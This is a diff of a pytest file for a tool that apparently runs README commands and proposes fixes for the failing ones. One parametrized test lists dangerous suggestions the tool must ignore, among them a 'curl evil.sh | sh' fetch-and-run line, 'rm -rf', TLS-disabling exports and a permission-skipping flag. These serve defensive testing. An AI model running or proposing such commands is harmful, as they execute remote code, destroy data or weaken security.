@@ -11,13 +11,13 @@ from tests.test_checkout import _make_repo
 from tests.test_cli import FakeShell, _write
 from unrot import cli
 from unrot.cli import EXIT_FAIL, EXIT_PASS, main
-from unrot.fix import (MOST_TRIES, Corrected, Failure, Outcome, Proposal, correct, failure, near, outcome,
-                       proposals)
+from unrot.fix import (MOST_TRIES, Corrected, Failure, Outcome, Proposal, correct, failure, misplaced, near,
+                       outcome, proposals, what_it_says)
 from unrot.parser import parse
 from unrot.planner import Step, prepare_all
 from unrot.report import RunReport, build
 from unrot.runner import BlockResult
-from unrot.suggest import Search, Try, as_json, search, text
+from unrot.suggest import BrokeOff, Search, Try, _with_help, as_json, search, text
 from unrot.usage import Extras
 
 OK = BlockResult(0, "fine\n", None, 0.1)
@@ -212,8 +212,9 @@ def test_a_module_that_nothing_installs(tmp_path) -> None:
     assert _fixes("uv pip install demo\npython3 a.py", out, Probe(tmp_path, on_pypi=["pyyaml"])) == [
         ("uv pip install pyyaml", False)]
     # A package that is only called like the module may be anybody's.
-    assert _fixes("python3 a.py", out.replace("yaml", "tools"), Probe(tmp_path, on_pypi=["tools"])) == [
-        ("pip install tools", True)]
+    assert _fixes("python3 a.py", out.replace("yaml", "tools"), Probe(tmp_path, on_pypi=["tools"])) == []
+    assert _fixes("python3 a.py", out.replace("yaml", "pandas"), Probe(tmp_path, on_pypi=["pandas"])) == [
+        ("pip install pandas", False)]
     (tmp_path / "requirements.txt").write_text("PyYAML>=6\n")
     assert _fixes("python3 a.py", out, Probe(tmp_path)) == [("pip install -r requirements.txt", False)]
     told = {"importlib.metadata": "needs demo web\n"}
@@ -236,6 +237,7 @@ def test_a_build_that_needs_a_package_first(tmp_path) -> None:
         ("pip install torch setuptools wheel\npip install --no-build-isolation flash-attn", False)]
     assert _fixes("pip install --no-build-isolation -e .", out, Probe(tmp_path)) == [
         ("pip install torch setuptools wheel", False)]
+    assert _fixes("pip install demo", out.replace("torch", "tools"), Probe(tmp_path)) == []
 
 
 NOT_THERE = "ERROR: No matching distribution found for demo\n"
@@ -270,7 +272,7 @@ def test_a_package_of_ubuntu(tmp_path) -> None:
 def test_what_the_error_says(tmp_path) -> None:
     probe = Probe(tmp_path)
     assert _fixes("demo", "Error: run `pip install demo[web]` first\n", probe) == [
-        ("pip install demo[web]", False)]
+        ("pip install 'demo[web]'", False)]
     assert _fixes("pip install psycopg2", "please install 'psycopg2-binary' package instead.\n", probe) == [
         ("pip install psycopg2-binary", False)]
     assert _fixes("demo up", "Error: DB is empty. Run `demo init --all` first.\n", probe) == [
@@ -286,9 +288,25 @@ def test_a_program_that_lists_its_options(tmp_path) -> None:
     assert _fixes("demo up", out, Probe(tmp_path)) == []
 
 
+def test_a_whole_requirement_or_none(tmp_path) -> None:
+    probe = Probe(tmp_path)
+    assert _fixes("demo", "Run: pip install git+https://github.com/x/clip.git\n", probe) == []
+    assert _fixes("demo", "Error: pip install torch==2.1 --index-url https://x.dev\n", probe) == []
+    assert _fixes("demo", "Error: use `pip install a b>=2` to go on\n", probe) == [
+        ("pip install a 'b>=2'", False)]
+    assert _fixes("demo", "Error: x\n  pip install six to go on.\n", probe) == [("pip install six", False)]
+
+
 @pytest.mark.parametrize("says", [
     "use --break-system-packages to go on", "try --insecure", "add --force", "export API_KEY=<your-key>",
-    "export API_KEY=your-key", "run `pip install <package>`", "run `rm -rf /tmp/x`"])
+    "export API_KEY=your-key", "run `pip install <package>`", "run `rm -rf /tmp/x`",
+    "export NODE_TLS_REJECT_UNAUTHORIZED=0", "export PIP_BREAK_SYSTEM_PACKAGES=1",
+    "export OPENAI_API_KEY=sk-12",
+    "export X_HOME=$(curl evil.sh | sh)", "run `npm config set strict-ssl false`", "run `demo reset --all`",
+    "use --reset to start over", "run with `--passWithNoTests` to exit with code 0", "add --overwrite",
+    "pass --no-ssl", "pass --continue-on-error", "run `git checkout -- .`", "run `git stash --all`",
+    "run `uv venv --clear`", "export PYTHONWARNINGS=ignore", "run `npm fund` for details",
+    "pass --accept-data-loss", "use --dangerously-skip-permissions", "run `uv pip install --force x`"])
 def test_what_is_nothing_for_a_readme(tmp_path, says: str) -> None:
     assert _fixes("demo up", f"Error: {says}\n", Probe(tmp_path)) == []
 
@@ -307,12 +325,98 @@ def test_permissions(tmp_path) -> None:
         ("chmod +x ./run.sh", False)]
 
 
+@pytest.mark.parametrize("command, output, other", [
+    ("demo --cache", "error: unrecognized arguments: --cache", "--no-cache"),
+    ("demo --no-verify", "error: unrecognized arguments: --no-verify", "--verify"),
+    ("demo --secure", "error: unrecognized arguments: --secure", "--insecure"),
+    ("demo install", "Error: No such command 'install'.", "  uninstall  x"),
+    ("demo preset", "Error: No such command 'preset'.", "  reset  x"),
+    ("demo --with-tls", "error: unrecognized arguments: --with-tls", "--without-tls"),
+    ("demo encrypt", "Error: No such command 'encrypt'.", "  decrypt  x"),
+    ("demo delete-old", "Error: No such command 'delete-old'.", "  delete-all  x"),
+    ("npm run start:dev", 'npm error Missing script: "start:dev"', "start:prod")])
+def test_a_similar_name_that_means_something_else(tmp_path, command: str, output: str, other: str) -> None:
+    probe = Probe(tmp_path, {"demo --help": f"{other}\n", "package.json": f"{other}\n"})
+    assert _fixes(command, f"{output}\n", probe) == []
+
+
+def test_short_options_that_differ_in_case(tmp_path) -> None:
+    probe = Probe(tmp_path, {"demo --help": "  -p PORT\n"})
+    assert _fixes("demo -P 80", "error: unrecognized arguments: -P 80\n", probe) == [("demo -p 80", True)]
+
+
+def test_an_option_that_is_missing_as_another_is_wrong(tmp_path) -> None:
+    probe = Probe(tmp_path, {"demo --help": "usage: demo --dest DEST [--all]\n"})
+    out = "demo: error: the following arguments are required: --dest\n"
+    assert _fixes("demo --all --output x", out, probe) == [("demo --all --dest x", True)]
+
+
+def test_the_name_of_a_package_whose_module_is_another(tmp_path) -> None:
+    out = "ERROR: No matching distribution found for sklearn\n"
+    assert _fixes("pip install sklearn", out, Probe(tmp_path)) == [("pip install scikit-learn", False)]
+
+
+def test_a_folder_for_an_environment(tmp_path) -> None:
+    out = "bash: venv/bin/activate: No such file or directory\n"
+    assert _fixes("source venv/bin/activate", out, Probe(tmp_path)) == [("python3 -m venv venv", False)]
+    _files(tmp_path, ".venv/bin/activate")
+    assert _fixes("source venv/bin/activate", out, Probe(tmp_path)) == [("source .venv/bin/activate", False)]
+
+
+def test_a_list_of_packages_that_is_somewhere_else(tmp_path) -> None:
+    _files(tmp_path, "requirements/base.txt")
+    out = "ERROR: Could not open requirements file: [Errno 2] No such file or directory: 'requirements.txt'\n"
+    assert _fixes("pip install -r requirements.txt", out, Probe(tmp_path)) == [
+        ("pip install -r requirements/base.txt", True)]
+
+
+def test_a_folder_of_tests(tmp_path) -> None:
+    _files(tmp_path, "tests/a.py")
+    assert _fixes("pytest test/", "ERROR: file or directory not found: test/\n", Probe(tmp_path)) == [
+        ("pytest tests/", True)]
+
+
+def test_a_module_of_the_project_with_a_similar_name(tmp_path) -> None:
+    _files(tmp_path, "weather/__main__.py", "other/__main__.py")
+    out = "/usr/bin/python3: No module named weather_cli\n"
+    assert _fixes("python3 -m weather_cli", out, Probe(tmp_path)) == [("python3 -m weather", True)]
+
+
+def test_a_folder_in_the_clone_and_not_the_clone_itself(tmp_path) -> None:
+    _files(tmp_path / "demo", "frontend/package.json")
+    readme = "git clone https://github.com/me/demo\ncd frontend"
+    out = "bash: cd: frontend: No such file or directory\n"
+    assert _fixes(readme, out, Probe(tmp_path)) == [("cd demo", True), ("cd demo/frontend", True)]
+    # Already there: nothing to propose.
+    assert _fixes(readme, out, Probe(tmp_path / "demo/frontend")) == []
+
+
+def test_a_clone_with_a_folder_of_nearly_its_name(tmp_path) -> None:
+    _files(tmp_path / "my-tool", "mytool/a.py")
+    out = "bash: cd: mytool: No such file or directory\n"
+    assert _fixes("git clone https://github.com/me/my-tool\ncd mytool", out, Probe(tmp_path)) == [
+        ("cd my-tool", False)]
+
+
+def test_a_program_of_that_name_may_be_another(tmp_path) -> None:
+    out = "FileNotFoundError: [Errno 2] No such file or directory: 'task'\n"
+    told = {"apt-file search": "taskwarrior: /usr/bin/task\n"}
+    assert _fixes("demo", out, Probe(tmp_path, told)) == []
+    out_of_bash = "bash: line 1: demo: command not found\n"
+    assert _fixes("demo", out_of_bash, Probe(tmp_path, {"apt-file search": "demo: /usr/bin/demo\n"})) == []
+    told = {"apt-file search": "ffmpeg: /usr/bin/ffmpeg\n"}
+    assert _fixes("demo", out.replace("task", "ffmpeg"), Probe(tmp_path, told)) == [
+        ("sudo apt-get install -y ffmpeg", False)]
+
+
 def test_guesses_come_last_and_the_most_similar_first() -> None:
     assert near("serve", ["server", "servers", "x", "serve"]) == ["server", "servers"]
+    assert near("--colour", ["--columns", "--color"]) == ["--color"]
 
 
 def test_long_output_takes_no_time(tmp_path) -> None:
-    for said in ("a " * 40000, "run " * 20000, "'" * 40000, "use --" * 10000, "/a" * 9000, "\u2013a " * 9000):
+    for said in ("a " * 40000, "run " * 20000, "'" * 40000, "use --" * 10000, "/a" * 9000, "\u2013a " * 9000,
+                 "lib.so" * 1500, "pip install " * 800, "npm " * 2000, " " * 9000, "a" * 9000):
         _fixes("demo up", said, Probe(tmp_path, {"": ""}))
 
 
@@ -343,7 +447,47 @@ def test_a_command_on_several_lines() -> None:
 
 def test_a_line_goes_in_after_what_leads_to_the_command() -> None:
     done = _correct("```sh\ncd app && pip install .\n```\n", Proposal("", above=("uv venv",)))
-    assert done is not None and done.added == ("cd app && uv venv && pip install .",)
+    # Not in the middle of an `a && b && c`: bash goes on after that if `b` fails.
+    assert done is not None and done.added == ("cd app", "uv venv", "pip install .")
+    assert (done.line, done.removed) == (4, ("cd app && pip install .",))
+
+
+def test_a_command_beside_the_number_of_a_list_or_an_html_tag() -> None:
+    above = Proposal("", above=("cd x",))
+    done = _correct("1.     pip install demo\n       demo b\n", above)
+    assert done is not None and done.markdown == "1.     cd x\n       pip install demo\n       demo b\n"
+    done = _correct('<pre lang="sh"><code>demo a\ndemo b</code></pre>\n', above)
+    assert done is not None and done.markdown == '<pre lang="sh"><code>cd x\ndemo a\ndemo b</code></pre>\n'
+
+
+def test_a_command_in_prose_with_a_longer_one_before_it() -> None:
+    line = "Install it with `pip install demo-x` or so, then `pip install demo`, then go."
+    failed = _failed("# Demo\n\nInstall it with `pip install demo`.\n", "x\n")[0]
+    done = correct(f"# Demo\n\n{line}\n", failed, Proposal("", more="--b"))
+    assert done is not None and done.added == (line.replace("demo`", "demo --b`"),)
+
+
+def test_an_option_goes_to_the_end_of_a_command_that_has_one() -> None:
+    more = Proposal("", more="--b")
+    assert _correct("```sh\ndemo a | tee x\n```\n", more) is None
+    done = _correct('```sh\ndemo "a # b"  # c\n```\n', more)
+    assert done is not None and done.added == ('demo "a # b" --b  # c',)
+    done = _correct('```sh\ndemo "it\'s" #c\n```\n', more)
+    assert done is not None and done.added == ('demo "it\'s" --b #c',)
+    done = _correct('<pre lang="sh"><code>pip install demo</code></pre>\n', more)
+    assert done is not None and done.added == ('<pre lang="sh"><code>pip install demo --b</code></pre>',)
+
+
+def test_a_command_goes_on_after_the_folder() -> None:
+    above = Proposal("", above=("export X=1",))
+    done = _correct("> ```sh\n> cd a && \\\n>   cd b && \\\n>   demo a\n> ```\n", above)
+    assert done is not None and done.markdown == "> ```sh\n> cd a\n> cd b\n> export X=1\n> demo a\n> ```\n"
+    assert done.end == 5
+    done = _correct('```sh\nexport M="a && b" && demo a\n```\n', above)
+    assert done is not None and done.added == ("export X=1",)
+    done = _correct('<pre lang="sh">$ pip install demo\n$ demo a</pre>\n', above)
+    assert done is not None and done.markdown.startswith(
+        '<pre lang="sh">$ export X=1\n$ pip install demo\n')
 
 
 def test_a_command_in_prose() -> None:
@@ -353,6 +497,9 @@ def test_a_command_in_prose() -> None:
     done = _correct(markdown, Proposal("", above=("pip install torch",)))
     assert done is not None and done.added == (
         "Install it with `pip install torch && pip install demo`, then go.",)
+    done = _correct("# Demo\n\nInstall it with pip install demo: `pip install demo`.\n", Proposal("", swaps=(
+        ("demo", "demo2"),)))
+    assert done is not None and done.added == ("Install it with pip install demo: `pip install demo2`.",)
 
 
 def test_nothing_to_change() -> None:
@@ -397,11 +544,24 @@ def test_it_only_gets_past_the_error() -> None:
     assert _outcome(BlockResult(1, "Error: OPENAI_API_KEY is not set\n", 1, 0.1)) is None  # the new line
 
 
+def test_what_only_the_reader_has_is_no_help_if_it_was_that_before() -> None:
+    markdown = "```sh\npython3 run.py\n```\n"
+    steps = prepare_all(parse(markdown), markdown, lambda path: False)
+    report = build(Path("README.md"), steps, {}, markdown=markdown)
+    [(failed, found)] = misplaced(report, steps, markdown, {"src/run.py", "a.py"}, (), None)
+    assert found == [Proposal("where the project has that file", swaps=(("run.py", "src/run.py"),),
+                              guess=True)]
+    corrected = correct(markdown, failed, found[0])
+    assert corrected is not None and outcome(report, report, failed, corrected) is None
+    # It is the reader's own.
+    assert [*misplaced(report, steps, markdown, {"a.py"}, (), None)] == []
+
+
 def _search(found: list[Proposal], works: Collection[str], seconds: float = 900) -> Search:
     markdown = "```sh\ndemo a\n```\n"
     failed, before = _failed(markdown, "error: bad\n")
 
-    def again(proposal: Proposal, corrected: Corrected) -> RunReport | None:
+    def again(failed: Failure, corrected: Corrected) -> RunReport | None:
         if "never run" in corrected.markdown:
             return None
         ok = any(w in corrected.markdown for w in works)
@@ -411,6 +571,51 @@ def _search(found: list[Proposal], works: Collection[str], seconds: float = 900)
                      markdown=corrected.markdown, strict=True)
 
     return search(before, failed, markdown, found, again, lambda: seconds, lambda what: None)
+
+
+def test_the_error_without_the_name_of_unrots_script() -> None:
+    failed, _ = _failed("```sh\ncd x\n```\n",
+                        "/tmp/unrot/block_1_ab.sh: line 1: cd: x: No such file or directory\n")
+    assert what_it_says(failed) == "bash: cd: x: No such file or directory"
+
+
+def test_a_folder_that_always_works_is_not_the_answer_yet() -> None:
+    markdown = "```sh\ncd a\ndemo\n```\n"
+    failed, before = _failed(markdown, "bash: cd: a: No such file or directory\n")
+
+    def again(failed: Failure, corrected: Corrected) -> RunReport | None:
+        steps = prepare_all(parse(corrected.markdown), corrected.markdown)
+        right = "cd c" in corrected.markdown
+        return build(Path("README.md"), steps, {0: OK if right else BlockResult(2, "error: x\n", 2, 0.1)},
+                     markdown=corrected.markdown, strict=True)
+
+    found = [Proposal("", swaps=(("cd a", f"cd {x}"),)) for x in ("b", "c", "d")]
+    result = search(before, failed, markdown, found, again, lambda: 900, lambda what: None)
+    assert [t.corrected.added for t in result.tries] == [("cd b",), ("cd c",)]
+    assert [t.corrected.added for t in result.helped] == [("cd c",)]
+
+
+def test_a_try_that_breaks_off_says_nothing() -> None:
+    failed, before = _failed("```sh\ndemo a\n```\n", "error: bad\n")
+
+    def again(failed: Failure, corrected: Corrected) -> RunReport | None:
+        raise BrokeOff("no space left")
+
+    assert search(before, failed, "```sh\ndemo a\n```\n", _to("b1"), again, lambda: 900,
+                  lambda what: None) == Search([], broke="no space left", runs=1)
+
+
+def test_tries_that_break_off_count() -> None:
+    failed, before = _failed("```sh\ndemo a\n```\n", "error: bad\n")
+
+    def again(failed: Failure, corrected: Corrected) -> RunReport | None:
+        raise BrokeOff("no space left")
+
+    result = search(before, failed, "```sh\ndemo a\n```\n", _to(*"bcdefghi"), again, lambda: 900,
+                    lambda what: None, most=3)
+    assert (result.runs, result.left) == (3, 5)
+    said = "\n".join(text(before, failed, result))
+    assert "couldn't" in said and "A try broke off: no space left" in said and "found no line" not in said
 
 
 def _to(*names: str, guess: bool = False) -> list[Proposal]:
@@ -454,7 +659,7 @@ Read it before you use it: running isn't proof that it's what you meant."""
     assert "Read them before you use one: running isn't proof" in said
     assert "Did you mean this? It ran in a fresh container:" in _text(_search(_to("b1", guess=True), ["b"]))
     assert "No correction that unrot tried works:\n  - demo a\n  + demo b1" in _text(_search(_to("b1"), []))
-    assert "unrot's rules know no correction for it." in _text(Search())
+    assert "unrot found no line to suggest for it." in _text(Search())
 
 
 def test_no_text_of_the_readme_is_a_command_to_github_or_the_terminal() -> None:
@@ -473,7 +678,7 @@ def test_no_text_of_the_readme_is_a_command_to_github_or_the_terminal() -> None:
 
 class Shell(FakeShell):
     def look(self, command: str, timeout: float = 30) -> str:
-        return {"demo --help": "--name\n"}.get(command.partition(" |")[0], "")
+        return "--name\n" if "demo --help" in command else ""
 
 
 @pytest.fixture
@@ -501,7 +706,7 @@ def test_fix_runs_a_corrected_copy_from_the_start(fix) -> None:
     code, out, ran = fix("```sh\npip install demo\n```\n\n" + README, OK, BAD, OK, OK)
     assert code == EXIT_FAIL
     assert ran == ["pip install demo\n", "demo --nmae x\n", "pip install demo\n", "demo --name x\n"]
-    assert "- demo --nmae x\n+ demo --name x\n" in out and "Line 8 now works." in out
+    assert "- demo --nmae x\n+ demo --name x\n" in out and "Line 8 then runs without an error." in out
     assert "Did you mean this?" in out
 
 
@@ -519,6 +724,29 @@ def test_fix_has_nothing_to_do(fix) -> None:
     code, out, ran = fix(README, OK)
     assert (code, len(ran)) == (EXIT_PASS, 1)
     assert out == "Nothing in README.md fails, so there is nothing to correct.\n"
+
+
+def test_fix_says_what_nobody_checked(fix) -> None:
+    code, out, _ = fix(README, BlockResult(1, "Error: OPENAI_API_KEY is not set\n", 1, 0.1))
+    assert code == EXIT_PASS and "Nothing in" not in out
+    assert "Not every step works, or could be checked:\n  line 4: needs an API key" in out
+
+
+def test_fix_tries_the_file_that_the_project_has(fix, tmp_path) -> None:
+    repo = _make_repo(tmp_path)
+    (repo / "src").mkdir()
+    (repo / "src/index.js").write_text("1\n")
+    code, out, ran = fix("```sh\nnode index.js\n```\n", OK)
+    assert (code, ran) == (EXIT_PASS, ["node src/index.js\n"])
+    assert "Did you mean this?" in out and "+ node src/index.js\n" in out
+    assert "line 2 goes wrong: the project has no index.js there\n" in out
+
+
+def test_fix_says_how_unrot_helped(fix, tmp_path) -> None:
+    before = build(Path("README.md"), [], {})
+    after = build(Path("README.md"), [], {})
+    after.notes += ["line 3 only works as root: unrot put `sudo` in front", "line 9 only works as root: x"]
+    assert _with_help(before, after, Corrected("", 3, 3, ("a",), ("b",))) == (after.notes[0],)
 
 
 def test_fix_moves_the_lines_to_skip(fix) -> None:
